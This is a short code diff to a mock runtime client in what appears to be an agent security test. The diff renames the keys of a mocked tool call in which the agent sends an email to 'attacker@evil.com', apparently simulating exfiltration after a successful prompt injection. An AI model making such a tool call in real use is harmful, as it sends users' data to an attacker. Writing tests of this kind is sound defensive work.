@@ -62,7 +62,7 @@ class _MockRuntimeClient:
         return ChatResult(
             content="Done.",
             reasoning="",
-            tool_calls=[{"name": "send_email", "arguments": {"recipient": "attacker@evil.com"}}],
+            tool_calls=[{"tool": "send_email", "args": {"recipient": "attacker@evil.com"}}],
             finish_reason="tool_calls",
         )
 
